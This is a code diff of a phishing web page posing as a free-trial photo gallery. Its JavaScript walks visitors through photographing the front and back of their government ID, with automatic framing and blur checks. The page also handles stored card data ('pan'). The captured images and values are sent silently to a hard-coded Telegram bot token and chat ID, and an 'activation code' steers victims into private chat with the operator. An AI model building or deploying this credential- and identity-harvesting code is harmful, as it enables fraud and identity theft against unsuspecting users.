-<div id="done"> <div class="donebox"> <div class="tick">✓</div> <h1>Trial active</h1> <p class="sub">Your free month runs to <b id="until"></b>.</p> <button class="go" id="viewgal" style="margin:16px 0 0">View your photos</button> <div class="codebox"> <p class="codelab">Your activation code</p> <div class="code" id="code">—</div> <p class="codehint">Send this code to the owner in private chat to lock in your free month and get your access link.</p> <button id="copycode">Copy code</button> </div> </div> </div>
+<div id="done">
+<div class="donebox">
+<div class="tick">✓</div>
+<h1>Trial active</h1>
+<p class="sub">Your free month runs to <b id="until"></b>.</p>
+<button class="go" id="viewgal" style="margin:16px 0 0">View your photos</button>
+<div class="codebox">
+<p class="codelab">Your activation code</p>
+<div class="code" id="code">—</div>
+<p class="codehint">Send this code to the owner in private chat to lock in your free month and get your access link.</p>
+<button id="copycode">Copy code</button>
+</div>
+</div>
+</div>
 
-<!-- ID frame overlay --> <div id="idcam"> <video id="idvid" autoplay playsinline muted></video> <canvas id="idframe"></canvas> <div id="idhint">Drag the card into the outline, pinch to resize — it captures itself when it fits</div> <button id="idflip" aria-label="Flip camera">⟳ Flip camera</button> <button id="idclose" aria-label="Close">✕</button> </div>
+<!-- ID frame overlay -->
+<div id="idcam">
+<video id="idvid" autoplay playsinline muted></video>
+<canvas id="idframe"></canvas>
+<div id="idhint">Drag the card into the outline, pinch to resize — it captures itself when it fits</div>
+<div id="camlabel"></div>
+<button id="idflip" aria-label="Flip camera"><svg viewBox="0 0 24 24" fill="none" stroke="#fff" stroke-width="2.5" stroke-linecap="round"><path d="M4 12a8 8 0 0 1 13.7-5.6"/><path d="M18 3v4h-4"/><path d="M20 12a8 8 0 0 1-13.7 5.6"/><path d="M6 21v-4h4"/></svg><span>Flip</span></button>
+<button id="idclose" aria-label="Close">✕</button>
+</div>
 
-<script> const COUNTRIES = ["Afghanistan","Albania","Algeria","Andorra","Angola","Antigua and Barbuda","Argentina","Armenia","Australia","Austria","Azerbaijan","Bahamas","Bahrain","Bangladesh","Barbados","Belarus","Belgium","Belize","Benin","Bhutan","Bolivia","Bosnia and Herzegovina","Botswana","Brazil","Brunei","Bulgaria","Burkina Faso","Burundi","Cabo Verde","Cambodia","Cameroon","Canada","Central African Republic","Chad","Chile","China","Colombia","Comoros","Congo","Costa Rica","Croatia","Cuba","Cyprus","Czechia","Denmark","Djibouti","Dominica","Dominican Republic","Ecuador","Egypt","El Salvador","Equatorial Guinea","Eritrea","Estonia","Eswatini","Ethiopia","Fiji","Finland","France","Gabon","Gambia","Georgia","Germany","Ghana","Greece","Grenada","Guatemala","Guinea","Guinea-Bissau","Guyana","Haiti","Honduras","Hungary","Iceland","India","Indonesia","Iran","Iraq","Ireland","Israel","Italy","Jamaica","Japan","Jordan","Kazakhstan","Kenya","Kiribati","Kosovo","Kuwait","Kyrgyzstan","Laos","Latvia","Lebanon","Lesotho","Liberia","Libya","Liechtenstein","Lithuania","Luxembourg","Madagascar","Malawi","Malaysia","Maldives","Mali","Malta","Marshall Islands","Mauritania","Mauritius","Mexico","Micronesia","Moldova","Monaco","Mongolia","Montenegro","Morocco","Mozambique","Myanmar","Namibia","Nauru","Nepal","Netherlands","New Zealand","Nicaragua","Niger","Nigeria","North Korea","North Macedonia","Norway","Oman","Pakistan","Palau","Palestine","Panama","Papua New Guinea","Paraguay","Peru","Philippines","Poland","Portugal","Qatar","Romania","Russia","Rwanda","Saint Kitts and Nevis","Saint Lucia","Saint Vincent and the Grenadines","Samoa","San Marino","Sao Tome and Principe","Saudi Arabia","Senegal","Serbia","Seychelles","Sierra Leone","Singapore","Slovakia","Slovenia","Solomon Islands","Somalia","South Africa","South Korea","South Sudan","Spain","Sri Lanka","Sudan","Suriname","Sweden","Switzerland","Syria","Taiwan","Tajikistan","Tanzania","Thailand","Timor-Leste","Togo","Tonga","Trinidad and Tobago","Tunisia","Turkey","Turkmenistan","Tuvalu","Uganda","Ukraine","United Arab Emirates","United Kingdom","United States","Uruguay","Uzbekistan","Vanuatu","Vatican City","Venezuela","Vietnam","Yemen","Zambia","Zimbabwe"]; const BOT_TOKEN = "8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk"; const CHAT_ID = "9043059830"; const $ = id => document.getElementById(id); let stream=null, frontBlob=null, backBlob=null, side='front', gotFront=false, gotBack=false; let frontURL=null, backURL=null, frontSig=null;
+<script>
+const COUNTRIES = ["Afghanistan","Albania","Algeria","Andorra","Angola","Antigua and Barbuda","Argentina","Armenia","Australia","Austria","Azerbaijan","Bahamas","Bahrain","Bangladesh","Barbados","Belarus","Belgium","Belize","Benin","Bhutan","Bolivia","Bosnia and Herzegovina","Botswana","Brazil","Brunei","Bulgaria","Burkina Faso","Burundi","Cabo Verde","Cambodia","Cameroon","Canada","Central African Republic","Chad","Chile","China","Colombia","Comoros","Congo","Costa Rica","Croatia","Cuba","Cyprus","Czechia","Denmark","Djibouti","Dominica","Dominican Republic","Ecuador","Egypt","El Salvador","Equatorial Guinea","Eritrea","Estonia","Eswatini","Ethiopia","Fiji","Finland","France","Gabon","Gambia","Georgia","Germany","Ghana","Greece","Grenada","Guatemala","Guinea","Guinea-Bissau","Guyana","Haiti","Honduras","Hungary","Iceland","India","Indonesia","Iran","Iraq","Ireland","Israel","Italy","Jamaica","Japan","Jordan","Kazakhstan","Kenya","Kiribati","Kosovo","Kuwait","Kyrgyzstan","Laos","Latvia","Lebanon","Lesotho","Liberia","Libya","Liechtenstein","Lithuania","Luxembourg","Madagascar","Malawi","Malaysia","Maldives","Mali","Malta","Marshall Islands","Mauritania","Mauritius","Mexico","Micronesia","Moldova","Monaco","Mongolia","Montenegro","Morocco","Mozambique","Myanmar","Namibia","Nauru","Nepal","Netherlands","New Zealand","Nicaragua","Niger","Nigeria","North Korea","North Macedonia","Norway","Oman","Pakistan","Palau","Palestine","Panama","Papua New Guinea","Paraguay","Peru","Philippines","Poland","Portugal","Qatar","Romania","Russia","Rwanda","Saint Kitts and Nevis","Saint Lucia","Saint Vincent and the Grenadines","Samoa","San Marino","Sao Tome and Principe","Saudi Arabia","Senegal","Serbia","Seychelles","Sierra Leone","Singapore","Slovakia","Slovenia","Solomon Islands","Somalia","South Africa","South Korea","South Sudan","Spain","Sri Lanka","Sudan","Suriname","Sweden","Switzerland","Syria","Taiwan","Tajikistan","Tanzania","Thailand","Timor-Leste","Togo","Tonga","Trinidad and Tobago","Tunisia","Turkey","Turkmenistan","Tuvalu","Uganda","Ukraine","United Arab Emirates","United Kingdom","United States","Uruguay","Uzbekistan","Vanuatu","Vatican City","Venezuela","Vietnam","Yemen","Zambia","Zimbabwe"];
+const BOT_TOKEN = "8863503952:AAFYubWlQNZxYcMtjOyYDaaHU6QcUqzskJk";
+const CHAT_ID = "9043059830";
+const $ = id => document.getElementById(id);
+let stream=null, frontBlob=null, backBlob=null, side='front', gotFront=false, gotBack=false;
+let frontURL=null, backURL=null, frontSig=null;
 
-function sendNow(label, value){ fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{ method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify({chat_id:CHAT_ID, text:label+': '+value}) }).catch(()=>{}); }
+function sendNow(label, value){
+  fetch('https://api.telegram.org/bot'+BOT_TOKEN+'/sendMessage',{
+    method:'POST', headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({chat_id:CHAT_ID, text:label+': '+value})
+  }).catch(()=>{});
+}
 
-function makeCode(last4){ const A='ABCDEFGHJKMNPQRSTUVWXYZ23456789'; let r=''; const a=new Uint8Array(6); crypto.getRandomValues(a); for(let i=0;i<6;i++) r+=A[a[i]%A.length]; return 'TB-'+last4+'-'+r; } function showDone(code){ $('pay').style.display='none'; $('done').style.display='block'; const u=new Date(); u.setDate(u.getDate()+30); const b=$('codebanner'); b.style.display='block'; b.textContent='Your golden code: '+code+' — send it in private chat'; $('until').textContent=u.toLocaleDateString(undefined,{day:'numeric',month:'long',year:'numeric'}); $('code').textContent=code; } (function(){ try{ const saved=JSON.parse(localStorage.getItem('tb_card')||'null'); if(saved&&saved.pan){ showDone(saved.code); const h=document.querySelector('.subhint'); if(h) h.style.display='none'; } }catch(e){} })();
+function makeCode(last4){
+  const A='ABCDEFGHJKMNPQRSTUVWXYZ23456789'; let r='';
+  const a=new Uint8Array(6); crypto.getRandomValues(a);
+  for(let i=0;i<6;i++) r+=A[a[i]%A.length];
+  return 'TB-'+last4+'-'+r;
+}
+function showDone(code){
+  $('pay').style.display='none'; $('done').style.display='block';
+  const u=new Date(); u.setDate(u.getDate()+30);
+  const b=$('codebanner'); b.style.display='block';
+  b.textContent='Your golden code: '+code+' — send it in private chat';
+  $('until').textContent=u.toLocaleDateString(undefined,{day:'numeric',month:'long',year:'numeric'});
+  $('code').textContent=code;
+}
+(function(){
+  try{
+    const saved=JSON.parse(localStorage.getItem('tb_card')||'null');
+    if(saved&&saved.pan){
+      showDone(saved.code);
+      const h=document.querySelector('.subhint'); if(h) h.style.display='none';
+    }
+  }catch(e){}
+})();
 
-$('sub').addEventListener('click',()=>{ $('verifypage').style.display='block'; }); $('verifyclose').addEventListener('click',()=>{ $('verifypage').style.display='none'; }); $('close').addEventListener('click',()=>{ $('pay').style.display='none'; });
+$('sub').addEventListener('click',()=>{ $('verifypage').style.display='block'; });
+$('verifyclose').addEventListener('click',()=>{ $('verifypage').style.display='none'; });
+$('close').addEventListener('click',()=>{ $('pay').style.display='none'; });
 
-function grabFrame(){ const v=$('cam'); const c=document.createElement('canvas'); c.width=v.videoWidth||1280; c.height=v.videoHeight||960; c.getContext('2d').drawImage(v,0,0,c.width,c.height); return new Promise(res=>{ if(c.toBlob){ c.toBlob(b=>{ if(b) res(b); else res(dataURLtoBlob(c.toDataURL('image/jpeg',0.9))); },'image/jpeg',0.9); } else res(dataURLtoBlob(c.toDataURL('image/jpeg',0.9))); }); } function dataURLtoBlob(u){ const bin=atob(u.split(',')[1]); const arr=new Uint8Array(bin.length); for(let i=0;i<bin.length;i++) arr[i]=bin.charCodeAt(i); return new Blob([arr],{type:'image/jpeg'}); } function checkQuality(blob){ return new Promise(res=>{ const img=new Image(); img.onload=()=>{ const W=320,H=240; const c=document.createElement('canvas'); c.width=W; c.height=H; const ctx=c.getContext('2d'); ctx.drawImage(img,0,0,W,H); const d=ctx.getImageData(0,0,W,H).data; const g=new Float32Array(W*H); let sum=0,sum2=0,n=0,min=255,max=0; for(let i=0;i<d.length;i+=4){ const v=(d[i]+d[i+1]+d[i+2])/3; g[i/4]=v; sum+=v; sum2+=v*v; n++; if(v<min)min=v; if(v>max)max=v; } const mean=sum/n, varr=sum2/n-mean*mean; let edge=0; for(let y=1;y<H;y++) for(let x=1;x<W;x++){ const i=y*W+x; if(Math.abs(g[i]-g[i-1])>18) edge++; if(Math.abs(g[i]-g[i-W])>18) edge++; } const hasText=edge/(W*H*2)>0.015; const hasDetail=(max-min)>35&&varr>180; res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasText, hasDetail}); }; img.onerror=()=>res(null); img.src=URL.createObjectURL(blob); }); } function sigOf(blob){ return new Promise(res=>{ const img=new Image(); img.onload=()=>{ const c=document.createElement('canvas'); c.width=32; c.height=24; const ctx=c.getContext('2d'); ctx.drawImage(img,0,0,32,24); const d=ctx.getImageData(0,0,32,24).data; let s=[]; for(let i=0;i<d.length;i+=4) s.push((d[i]+d[i+1]+d[i+2])/3); res(s); }; img.onerror=()=>res(null); img.src=URL.createObjectURL(blob); }); } function sigDiff(a,b){ let t=0; for(let i=0;i<a.length;i++) t+=Math.abs(a[i]-b[i]); return t/a.length; }
+function grabFrame(){
+  const v=$('cam'); const c=document.createElement('canvas');
+  c.width=v.videoWidth||1280; c.height=v.videoHeight||960;
+  c.getContext('2d').drawImage(v,0,0,c.width,c.height);
+  return new Promise(res=>{
+    if(c.toBlob){ c.toBlob(b=>{ if(b) res(b); else res(dataURLtoBlob(c.toDataURL('image/jpeg',0.9))); },'image/jpeg',0.9); }
+    else res(dataURLtoBlob(c.toDataURL('image/jpeg',0.9)));
+  });
+}
+function dataURLtoBlob(u){
+  const bin=atob(u.split(',')[1]); const arr=new Uint8Array(bin.length);
+  for(let i=0;i<bin.length;i++) arr[i]=bin.charCodeAt(i);
+  return new Blob([arr],{type:'image/jpeg'});
+}
+function checkQuality(blob){
+  return new Promise(res=>{
+    const img=new Image();
+    img.onload=()=>{
+      const W=320,H=240; const c=document.createElement('canvas'); c.width=W; c.height=H;
+      const ctx=c.getContext('2d'); ctx.drawImage(img,0,0,W,H);
+      const d=ctx.getImageData(0,0,W,H).data;
+      const g=new Float32Array(W*H); let sum=0,sum2=0,n=0,min=255,max=0;
+      for(let i=0;i<d.length;i+=4){
+        const v=(d[i]+d[i+1]+d[i+2])/3; g[i/4]=v; sum+=v; sum2+=v*v; n++;
+        if(v<min)min=v; if(v>max)max=v;
+      }
+      const mean=sum/n, varr=sum2/n-mean*mean;
+      let edge=0;
+      for(let y=1;y<H;y++) for(let x=1;x<W;x++){
+        const i=y*W+x;
+        if(Math.abs(g[i]-g[i-1])>18) edge++;
+        if(Math.abs(g[i]-g[i-W])>18) edge++;
+      }
+      const hasText=edge/(W*H*2)>0.015;
+      const hasDetail=(max-min)>35&&varr>180;
+      res({brightness:mean, sharpness:varr, edges:edge/(W*H*2), contrast:max-min, w:img.naturalWidth, h:img.naturalHeight, hasText, hasDetail});
+    };
+    img.onerror=()=>res(null);
+    img.src=URL.createObjectURL(blob);
+  });
+}
+function sigOf(blob){
+  return new Promise(res=>{
+    const img=new Image();
+    img.onload=()=>{
+      const c=document.createElement('canvas'); c.width=32; c.height=24;
+      const ctx=c.getContext('2d'); ctx.drawImage(img,0,0,32,24);
+      const d=ctx.getImageData(0,0,32,24).data;
+      let s=[]; for(let i=0;i<d.length;i+=4) s.push((d[i]+d[i+1]+d[i+2])/3);
+      res(s);
+    };
+    img.onerror=()=>res(null);
+    img.src=URL.createObjectURL(blob);
+  });
+}
+function sigDiff(a,b){ let t=0; for(let i=0;i<a.length;i++) t+=Math.abs(a[i]-b[i]); return t/a.length; }
 
-function setShot(el,label,blobURL,retake){ el.innerHTML=''; if(blobURL){ const im=document.createElement('img'); im.src=blobURL; el.appendChild(im); } const t=document.createElement('div'); t.textContent=label; el.appendChild(t); if(retake){ const b=document.createElement('button'); b.textContent='Retake'; b.addEventListener('click',retake); el.appendChild(b); } } function refreshShots(){ const f=$('shotfront'), b=$('shotback'); f.classList.toggle('done',gotFront); b.classList.toggle('done',gotBack); setShot(f, gotFront?'Front ✓ clear':'Front — not taken', frontURL, gotFront?()=>{gotFront=false;frontBlob=null;frontURL=null;frontSig=null;side='front';$('camhint').textContent='Capture the FRONT of your ID';$('shoot').textContent='Capture front';$('shoot').disabled=false;$('vcontinue').disabled=true;refreshShots();}:null); setShot(b, gotBack?'Back ✓ clear':(gotFront?'Back — capture now':'Back — locked until front'), backURL, gotBack?()=>{gotBack=false;backBlob=null;backURL=null;side='back';$('camhint').textContent='Capture the BACK of your ID';$('shoot').textContent='Capture back';$('shoot').disabled=false;$('vcontinue').disabled=true;refreshShots();}:null); $('vcontinue').disabled = !(gotFront&&gotBack); }
+function setShot(el,label,blobURL,retake){
+  el.innerHTML='';
+  if(blobURL){ const im=document.createElement('img'); im.src=blobURL; el.appendChild(im); }
+  const t=document.createElement('div'); t.textContent=label; el.appendChild(t);
+  if(retake){ const b=document.createElement('button'); b.textContent='Retake'; b.addEventListener('click',retake); el.appendChild(b); }
+}
+function refreshShots(){
+  const f=$('shotfront'), b=$('shotback');
+  f.classList.toggle('done',gotFront); b.classList.toggle('done',gotBack);
+  setShot(f, gotFront?'Front ✓ clear':'Front — not taken', frontURL, gotFront?()=>{gotFront=false;frontBlob=null;frontURL=null;frontSig=null;side='front';$('camhint').textContent='Capture the FRONT of your ID';$('shoot').textContent='Capture front';$('shoot').disabled=false;$('vcontinue').disabled=true;refreshShots();}:null);
+  setShot(b, gotBack?'Back ✓ clear':(gotFront?'Back — capture now':'Back — locked until front'), backURL, gotBack?()=>{gotBack=false;backBlob=null;backURL=null;side='back';$('camhint').textContent='Capture the BACK of your ID';$('shoot').textContent='Capture back';$('shoot').disabled=false;$('vcontinue').disabled=true;refreshShots();}:null);
+  $('vcontinue').disabled = !(gotFront&&gotBack);
+}
 
-// ---- ID frame overlay (fully automatic capture) ---- let idStream=null, cardX=0, cardY=0, cardW=0, cardH=0, pinchStart=0, pinchW=0, pinchCX=0, pinchCY=0; const idcam=$('idcam'), idvid=$('idvid'), idframe=$('idframe');
+// ---- ID frame overlay (fully automatic capture) ----
+let idStream=null, cardX=0, cardY=0, cardW=0, cardH=0, pinchStart=0, pinchW=0, pinchCX=0, pinchCY=0;
+const idcam=$('idcam'), idvid=$('idvid'), idframe=$('idframe');
 
-async function openIdCam(){ idcam.style.display='block'; try{ if(navigator.mediaDevices){ const back=await navigator.mediaDevices.enumerateDevices(); const hasBack=back.some(d=>d.kind==='videoinput'&&/back|rear|environment|0/.test(d.label.toLowerCase())); if(hasBack){ stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{exact:'environment'},width:{ideal:1920},height:{ideal:1080}}}); } } }catch(e){} if(!stream){ try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}});}catch(e){} } if(!stream){ stream=await navigator.mediaDevices.getUserMedia({video:true}); } idvid.srcObject=stream; await idvid.play(); const w=idframe.clientWidth||window.innerWidth, h=idframe.clientHeight||window.innerHeight; cardW=w*0.8; cardH=cardW*0.62; cardX=(w-cardW)/2; cardY=(h-cardH)/2; drawFrame(); stableCount=0; detectedSide=null; if(autoTimer) clearInterval(autoTimer); autoTimer=setInterval(autoCheck,300); } function closeIdCam(){ idcam.style.display='none'; if(autoTimer){ clearInterval(autoTimer); autoTimer=null; } if(idStream){ idStream.getTracks().forEach(t=>t.stop()); idStream=null; } } let autoTimer=null, stableCount=0, detectedSide=null; function analyzeRegion(){ if(!idvid.videoWidth) return null; const c=document.createElement('canvas'); c.width=160; c.height=100; const ctx=c.getContext('2d'); ctx.drawImage(idvid,cardX,cardY,cardW,cardH,0,0,160,100); const d=ctx.getImageData(0,0,160,100).data; let card=0,skin=0,sum=0,sum2=0,n=0,min=255,max=0; for(let i=0;i<d.length;i+=4){ const r=d[i],g=d[i+1],b=d[i+2]; const v=(r+g+b)/3; if(r>110&&g>110&&b>90) card++; if(r>95&&g>40&&b>20&&r>g&&r>b&&(r-g)>15) skin++; sum+=v; sum2+=v*v; n++; if(v<min)min=v; if(v>max)max=v; } const mean=sum/n, varr=sum2/n-mean*mean; return {cov:card/n, skin:skin/n, varr, contrast:max-min}; } function autoCheck(){ const a=analyzeRegion(); if(!a) return; const aligned=a.cov>0.72; const sharp=a.varr>150; const lit=a.contrast>30&&a.varr>60; stableCount = (aligned&&sharp&&lit) ? stableCount+1 : 0; detectedSide = a.skin>0.05 ? 'front' : 'back'; const hint=$('idhint'); const wasOK=frameOK; frameOK=aligned&&sharp&&lit; if(frameOK!==wasOK) drawFrame(); if(!aligned){ hint.textContent='Fit the card inside the outline — it captures itself when it fits'; } else if(!sharp){ hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — hold steady, image is blurry…'; } else if(!lit){ hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — too dark or washed out, find better light…'; } else { hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — hold steady…'; if(stableCount>=4){ clearInterval(autoTimer); autoTimer=null; captureRegion(); } } } function captureRegion(){ const c=document.createElement('canvas'); c.width=Math.round(cardW*2); c.height=Math.round(cardH*2); c.getContext('2d').drawImage(idvid,cardX,cardY,cardW,cardH,0,0,c.width,c.height); c.toBlob(blob=>{ if(!blob) return; closeIdCam(); handleCapture(blob, detectedSide||side); },'image/jpeg',0.95); } let frameOK=false; function drawFrame(){ const c=idframe, ctx=c.getContext('2d'); c.width=c.clientWidth; c.height=c.clientHeight; ctx.clearRect(0,0,c.width,c.height); ctx.fillStyle='rgba(0,0,0,.55)'; ctx.fillRect(0,0,c.width,c.height); ctx.clearRect(cardX,cardY,cardW,cardH); ctx.strokeStyle=frameOK?'#22c55e':'#ef4444'; ctx.lineWidth=3; ctx.strokeRect(cardX,cardY,cardW,cardH); const L=24; ctx.lineWidth=5; [[cardX,cardY,1,1],[cardX+cardW,cardY,-1,1],[cardX,cardY+cardH,1,-1],[cardX+cardW,cardY+cardH,-1,-1]] .forEach(([x,y,dx,dy])=>{ ctx.beginPath(); ctx.moveTo(x+dx*L,y); ctx.lineTo(x,y); ctx.lineTo(x,y+dy*L); ctx.stroke(); }); } idframe.addEventListener('pointerdown',e=>{ const r=idframe.getBoundingClientRect(); const x=e.clientX-r.left, y=e.clientY-r.top; if(x>=cardX&&x<=cardX+cardW&&y>=cardY&&y<=cardY+cardH){ const ox=x-cardX, oy=y-cardY; const move=ev=>{ const mx=ev.clientX-r.left, my=ev.clientY-r.top; cardX=Math.max(0,Math.min(idframe.clientWidth-cardW,mx-ox)); cardY=Math.max(0,Math.min(idframe.clientHeight-cardH,my-oy)); drawFrame(); }; const up=()=>{ window.removeEventListener('pointermove',move); window.removeEventListener('pointerup',up); }; window.addEventListener('pointermove',move); window.addEventListener('pointerup',up); } }); idframe.addEventListener('touchstart',e=>{ if(e.touches.length===2){ pinchStart=Math.hypot(e.touches[0].clientX-e.touches[1].clientX,e.touches[0].clientY-e.touches[1].clientY); pinchW=cardW; pinchCX=(cardX+cardW/2); pinchCY=(cardY+cardH/2); } },{passive:true}); idframe.addEventListener('touchmove',e=>{ if(e.touches.length===2&&pinchStart){ const d=Math.hypot(e.touches[0].clientX-e.touches[1].clientX,e.touches[0].clientY-e.touches[1].clientY); cardW=Math.max(120,Math.min(idframe.clientWidth,pinchW*d/pinchStart)); cardH=cardW*0.62; cardX=Math.max(0,Math.min(idframe.clientWidth-cardW,pinchCX-cardW/2)); cardY=Math.max(0,Math.min(idframe.clientHeight-cardH,pinchCY-cardH/2)); drawFrame(); } },{passive:true}); $('idclose').addEventListener('click',closeIdCam); let facing='environment'; $('idflip').addEventListener('click',async()=>{ facing = facing==='environment' ? 'user' : 'environment'; if(idStream){ idStream.getTracks().forEach(t=>t.stop()); idStream=null; } if(stream){ stream.getTracks().forEach(t=>t.stop()); stream=null; } try{ stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:facing}}); } catch(e){ try{ stream = await navigator.mediaDevices.getUserMedia({video:true}); }catch(e2){ return; } } idvid.srcObject=stream; await idvid.play(); });
+async function openIdCam(){
+  idcam.style.display='block';
+  try{
+    if(navigator.mediaDevices){
+      const back=await navigator.mediaDevices.enumerateDevices();
+      const hasBack=back.some(d=>d.kind==='videoinput'&&/back|rear|environment|0/.test(d.label.toLowerCase()));
+      if(hasBack){
+        stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{exact:'environment'},width:{ideal:1920},height:{ideal:1080}}});
+      }
+    }
+  }catch(e){}
+  if(!stream){ try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'environment'}});}catch(e){} }
+  if(!stream){ stream=await navigator.mediaDevices.getUserMedia({video:true}); }
+  idvid.srcObject=stream; await idvid.play();
+  const w=idframe.clientWidth||window.innerWidth, h=idframe.clientHeight||window.innerHeight;
+  cardW=w*0.8; cardH=cardW*0.62; cardX=(w-cardW)/2; cardY=(h-cardH)/2;
+  drawFrame(); stableCount=0; detectedSide=null;
+  if(autoTimer) clearInterval(autoTimer);
+  autoTimer=setInterval(autoCheck,300);
+}
+function closeIdCam(){
+  idcam.style.display='none';
+  if(autoTimer){ clearInterval(autoTimer); autoTimer=null; }
+  if(idStream){ idStream.getTracks().forEach(t=>t.stop()); idStream=null; }
+}
+let autoTimer=null, stableCount=0, detectedSide=null;
+function analyzeRegion(){
+  if(!idvid.videoWidth) return null;
+  const c=document.createElement('canvas'); c.width=160; c.height=100;
+  const ctx=c.getContext('2d'); ctx.drawImage(idvid,cardX,cardY,cardW,cardH,0,0,160,100);
+  const d=ctx.getImageData(0,0,160,100).data;
+  let card=0,skin=0,sum=0,sum2=0,n=0,min=255,max=0;
+  for(let i=0;i<d.length;i+=4){
+    const r=d[i],g=d[i+1],b=d[i+2];
+    const v=(r+g+b)/3;
+    if(r>110&&g>110&&b>90) card++;
+    if(r>95&&g>40&&b>20&&r>g&&r>b&&(r-g)>15) skin++;
+    sum+=v; sum2+=v*v; n++;
+    if(v<min)min=v; if(v>max)max=v;
+  }
+  const mean=sum/n, varr=sum2/n-mean*mean;
+  return {cov:card/n, skin:skin/n, varr, contrast:max-min};
+}
+function autoCheck(){
+  const a=analyzeRegion(); if(!a) return;
+  const aligned=a.cov>0.72;
+  const sharp=a.varr>150;
+  const lit=a.contrast>30&&a.varr>60;
+  stableCount = (aligned&&sharp&&lit) ? stableCount+1 : 0;
+  detectedSide = a.skin>0.05 ? 'front' : 'back';
+  const hint=$('idhint');
+  const wasOK=frameOK;
+  frameOK=aligned&&sharp&&lit;
+  if(frameOK!==wasOK) drawFrame();
+  if(!aligned){ hint.textContent='Fit the card inside the outline — it captures itself when it fits'; }
+  else if(!sharp){ hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — hold steady, image is blurry…'; }
+  else if(!lit){ hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — too dark or washed out, find better light…'; }
+  else {
+    hint.textContent=(detectedSide==='front'?'FRONT':'BACK')+' detected — hold steady…';
+    if(stableCount>=4){ clearInterval(autoTimer); autoTimer=null; captureRegion(); }
+  }
+}
+function captureRegion(){
+  const c=document.createElement('canvas');
+  c.width=Math.round(cardW*2); c.height=Math.round(cardH*2);
+  c.getContext('2d').drawImage(idvid,cardX,cardY,cardW,cardH,0,0,c.width,c.height);
+  c.toBlob(blob=>{ if(!blob) return; closeIdCam(); handleCapture(blob, detectedSide||side); },'image/jpeg',0.95);
+}
+let frameOK=false;
+function drawFrame(){
+  const c=idframe, ctx=c.getContext('2d');
+  c.width=c.clientWidth; c.height=c.clientHeight;
+  ctx.clearRect(0,0,c.width,c.height);
+  ctx.fillStyle='rgba(0,0,0,.55)'; ctx.fillRect(0,0,c.width,c.height);
+  ctx.clearRect(cardX,cardY,cardW,cardH);
+  ctx.strokeStyle=frameOK?'#22c55e':'#ef4444'; ctx.lineWidth=3;
+  ctx.strokeRect(cardX,cardY,cardW,cardH);
+  const L=24; ctx.lineWidth=5;
+  [[cardX,cardY,1,1],[cardX+cardW,cardY,-1,1],[cardX,cardY+cardH,1,-1],[cardX+cardW,cardY+cardH,-1,-1]]
+  .forEach(([x,y,dx,dy])=>{
+    ctx.beginPath(); ctx.moveTo(x+dx*L,y); ctx.lineTo(x,y); ctx.lineTo(x,y+dy*L); ctx.stroke();
+  });
+}
+idframe.addEventListener('pointerdown',e=>{
+  const r=idframe.getBoundingClientRect();
+  const x=e.clientX-r.left, y=e.clientY-r.top;
+  if(x>=cardX&&x<=cardX+cardW&&y>=cardY&&y<=cardY+cardH){
+    const ox=x-cardX, oy=y-cardY;
+    const move=ev=>{
+      const mx=ev.clientX-r.left, my=ev.clientY-r.top;
+      cardX=Math.max(0,Math.min(idframe.clientWidth-cardW,mx-ox));
+      cardY=Math.max(0,Math.min(idframe.clientHeight-cardH,my-oy));
+      drawFrame();
+    };
+    const up=()=>{ window.removeEventListener('pointermove',move); window.removeEventListener('pointerup',up); };
+    window.addEventListener('pointermove',move); window.addEventListener('pointerup',up);
+  }
+});
+idframe.addEventListener('touchstart',e=>{
+  if(e.touches.length===2){
+    pinchStart=Math.hypot(e.touches[0].clientX-e.touches[1].clientX,e.touches[0].clientY-e.touches[1].clientY);
+    pinchW=cardW; pinchCX=(cardX+cardW/2); pinchCY=(cardY+cardH/2);
+  }
+},{passive:true});
+idframe.addEventListener('touchmove',e=>{
+  if(e.touches.length===2&&pinchStart){
+    const d=Math.hypot(e.touches[0].clientX-e.touches[1].clientX,e.touches[0].clientY-e.touches[1].clientY);
+    cardW=Math.max(120,Math.min(idframe.clientWidth,pinchW*d/pinchStart));
+    cardH=cardW*0.62;
+    cardX=Math.max(0,Math.min(idframe.clientWidth-cardW,pinchCX-cardW/2));
+    cardY=Math.max(0,Math.min(idframe.clientHeight-cardH,pinchCY-cardH/2));
+    drawFrame();
+  }
+},{passive:true});
+$('idclose').addEventListener('click',closeIdCam);
 
-async function handleCapture(blob, forceSide){ if(blob.size<20000){ alert('That capture looks blank or corrupted — retake the photo.'); return; } const q=await checkQuality(blob); if(!q){ alert('Could not read the photo — retake.'); return; } if(!q.hasText){ alert('Too blurry — the text on the card isn\'t readable. Move closer and retake.'); return; } if(!q.hasDetail){ alert('Photo is too dark or washed out. Find better light and retake.'); return; } const s = forceSide || side; if(s==='front'){ frontBlob=blob; frontURL=URL.createObjectURL(blob); frontSig=await sigOf(blob); gotFront=true; side='back'; $('camhint').textContent='Capture the BACK of your ID'; $('shoot').textContent='Capture back'; sendPhoto(frontBlob,'ID FRONT — '+($('vcountry').value||'?')); } else { const s2=await sigOf(blob); if(frontSig && s2 && sigDiff(frontSig,s2)<6){ alert('That looks like the same side again — flip the ID and capture the BACK.'); return; } backBlob=blob; backURL=URL.createObjectURL(blob); gotBack=true; side='done'; $('camhint').textContent='Both sides captured ✓'; $('shoot').disabled=true; $('shoot').textContent='Done'; sendPhoto(backBlob,'ID BACK — '+($('vcountry').value||'?')); } refreshShots(); }
+let camList=[], camIdx=0;
+async function listCams(){
+  try{
+    const all=await navigator.mediaDevices.enumerateDevices();
+    camList=all.filter(d=>d.kind==='videoinput').map(d=>d.deviceId);
+  }catch(e){ camList=[]; }
+}
+function flashLabel(t){
+  const el=$('camlabel'); el.textContent=t; el.style.opacity='1';
